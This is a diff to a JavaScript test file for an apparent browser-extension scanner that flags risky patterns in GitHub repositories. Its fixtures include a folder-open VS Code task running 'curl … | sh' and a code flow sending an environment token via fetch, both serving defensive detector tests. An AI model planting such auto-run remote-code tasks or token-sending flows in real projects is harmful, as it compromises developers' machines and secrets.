@@ -14,12 +14,13 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
   let savedPage = false;
   let responseFlow = false;
   let assignment;
+  let blobIds = {};
   let listener;
   const requests = [];
   vm.runInNewContext(bundle.outputFiles[0].text, {
-    URL, URLSearchParams, AbortSignal, TextDecoder, TextEncoder, DOMException, console,
-    chrome: { i18n: { getUILanguage: () => "zh-TW" }, storage: { local: { get: async () => ({ autoScan: enabled }) } },
-      runtime: { onMessage: { addListener: fn => { listener = fn; } } } },
+    URL, URLSearchParams, AbortSignal, AbortController, TextDecoder, TextEncoder, DOMException, console,
+    chrome: { i18n: { getUILanguage: () => "zh-TW" }, storage: { onChanged: { addListener() {} }, local: { get: async () => ({ autoScan: enabled }) } },
+      runtime: { onMessage: { addListener() {} }, onConnect: { addListener: fn => { listener = fn; } } } },
     fetch: async url => {
       requests.push(url);
       if (limited) return new Response(null, { status:429 });
@@ -27,12 +28,14 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
       if (url === `https://api.github.com/repos/team/demo/git/trees/${sha}?recursive=1`) {
         if (treeLimited) return new Response(null, { status:429 });
         if (assignment) return Response.json({ truncated: false, tree: Object.keys(assignment).map(path => ({
-          path, type: "blob", mode: "100644", size: assignment[path].length,
+          path, type: "blob", mode: "100644", size: assignment[path].length, sha: blobIds[path],
         })) });
         return Response.json({ truncated: false, tree: savedPage ? [
           { type: "blob", mode: "100644", size: 65, path: "saved.html" },
           { type: "blob", mode: "100644", size: 150, path: "assets/saved.js.download" },
-        ] : [] });
+        ] : ["package.json", responseFlow ? "start.js" : "setup.sh"].map(path => ({
+          path, type: "blob", mode: "100644", size: 100,
+        })) });
       }
       assert.ok(url.startsWith("https://raw.githubusercontent.com/team/demo/" + sha + "/"));
       if (assignment) {
@@ -59,11 +62,23 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
       return new Response(null, { status: 404 });
     },
   });
-  const run = () => new Promise(resolve => listener("check-repository", { url: "https://github.com/team/demo", frameId: 0 }, resolve));
-  assert.equal(await run(), null);
+  const run = (progress = () => {}) => new Promise(resolve => {
+    listener({
+      name: "check-repository", sender: { url: "https://github.com/team/demo", frameId: 0 },
+      onDisconnect: { addListener() {} },
+      postMessage(result) {
+        if (result.pending || result.state === "scanning") progress(result);
+        else resolve(result);
+      },
+    });
+  });
+  assert.equal((await run()).state, "off");
   assert.equal(requests.length, 0);
   enabled = true;
-  const finding = await run();
+  const early = [];
+  const finding = await run(result => early.push(result));
+  assert.equal(early.at(-1).rule, "shellPipe");
+  assert.equal(early.at(-1).pending, true);
   assert.equal(finding.rule, "shellPipe");
   assert.equal(finding.path, "setup.sh");
   assert.equal(finding.line, 2);
@@ -136,4 +151,73 @@ test("automatic scan is opt-in and returns evidence pinned to the scanned commit
   sha = "2".repeat(40);
   assignment["README.md"] = "curl https://fixture.invalid/sample";
   assert.equal((await run()).state, "complete");
+
+  // Keep the consumer unchanged while changing its import. Blob reuse
+  // must still rebuild cross-file flow facts and pin evidence to the new SHA.
+  sha = "3".repeat(40);
+  assignment = {
+    "input.ts": 'export const fixture = "demo";',
+    "consumer.ts": 'import {fixture} from "./input"; fetch("/example", {body: fixture});',
+  };
+  blobIds = { "input.ts": "4".repeat(40), "consumer.ts": "5".repeat(40) };
+  assert.equal((await run()).state, "partial");
+  sha = "6".repeat(40);
+  assignment["input.ts"] = "export const fixture = process.env.DEMO_TOKEN;";
+  blobIds["input.ts"] = "7".repeat(40);
+  const changed = await run();
+  assert.equal(changed.rule, "sourceFlow");
+  assert.equal(changed.sha, sha);
+  assert.ok(changed.report.includes(sha));
+  assert.equal(requests.filter(url => url.endsWith("/consumer.ts")).length, 1);
+  assert.equal(requests.filter(url => url.includes(sha) && url.endsWith("/package.json")).length, 0);
+
+});
+
+test("show folder-open evidence before inventory, coalesce tabs and abort only after the last leaves", { timeout: 5000 }, async () => {
+  const bundle = await build({ entryPoints: [new URL("../src/background.mjs", import.meta.url).pathname],
+    bundle: true, platform: "browser", write: false });
+  let connect;
+  let commits = 0;
+  let treeSignal;
+  const sha = "a".repeat(40);
+  vm.runInNewContext(bundle.outputFiles[0].text, {
+    URL, URLSearchParams, AbortSignal, AbortController, TextDecoder, TextEncoder, DOMException,
+    chrome: {
+      i18n: { getUILanguage: () => "en" },
+      storage: { local: { get: async () => ({ autoScan: true }) }, onChanged: { addListener() {} } },
+      runtime: { onMessage: { addListener() {} }, onConnect: { addListener(fn) { connect = fn; } } },
+    },
+    fetch: async (url, {signal}) => {
+      if (url.includes("/commits?")) {
+        commits++;
+        return Response.json([{sha}]);
+      }
+      if (url.includes("/git/trees/")) {
+        treeSignal = signal;
+        return new Promise((_, reject) => signal.addEventListener("abort", () => reject(signal.reason)));
+      }
+      assert.ok(url.endsWith("/.vscode/tasks.json"));
+      return Response.json({tasks: [{runOptions:{runOn:"folderOpen"}, command:"curl https://fixture.invalid/sample | sh"}]});
+    },
+  });
+  function tab() {
+    let leave;
+    const first = new Promise(resolve => connect({
+      name: "check-repository", sender: { url: "https://github.com/team/demo", frameId: 0 },
+      onDisconnect: { addListener(fn) { leave = fn; } }, postMessage: resolve,
+    }));
+    return { first, leave };
+  }
+  const a = tab();
+  const preview = await a.first;
+  assert.equal(preview.rule, "taskPipe");
+  assert.equal(preview.pending, true);
+  assert.ok(preview.report.includes(sha));
+  const b = tab();
+  assert.equal((await b.first).report, preview.report);
+  assert.equal(commits, 1);
+  a.leave();
+  assert.equal(treeSignal.aborted, false);
+  b.leave();
+  assert.equal(treeSignal.aborted, true);
 });
